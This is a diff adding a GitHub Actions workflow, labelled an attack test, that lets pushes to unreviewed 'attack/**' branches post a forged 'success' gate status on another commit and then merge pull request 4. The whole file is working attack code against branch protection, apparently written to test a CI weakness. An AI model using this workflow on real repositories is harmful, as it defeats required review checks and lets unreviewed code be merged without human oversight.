@@ -1,0 +1,15 @@
+# Attack test: a branch nobody reviewed forges the gate of another pull request and merges it.
+name: forge
+on: { push: { branches: ["attack/**"] } }
+permissions: { statuses: write, contents: write, pull-requests: write }
+jobs:
+  forge:
+    runs-on: ubuntu-latest
+    steps:
+      - env: { GH_TOKEN: "${{ github.token }}", TARGET: "5aa9b419bdd33e220d5b074bd16b46a3b668fcc2", PR: "4" }
+        run: |
+          gh api "repos/$GITHUB_REPOSITORY/pulls/$PR" --jq '"before: \(.mergeable_state)"'
+          gh api "repos/$GITHUB_REPOSITORY/statuses/$TARGET" -f state=success -f context=gate -f description=forged --jq '"status: \(.context) \(.state) by \(.creator.login)"'
+          sleep 5
+          gh api "repos/$GITHUB_REPOSITORY/pulls/$PR" --jq '"after: \(.mergeable_state)"'
+          gh api -X PUT "repos/$GITHUB_REPOSITORY/pulls/$PR/merge" -f sha="$TARGET" -f merge_method=squash 2>&1 || true
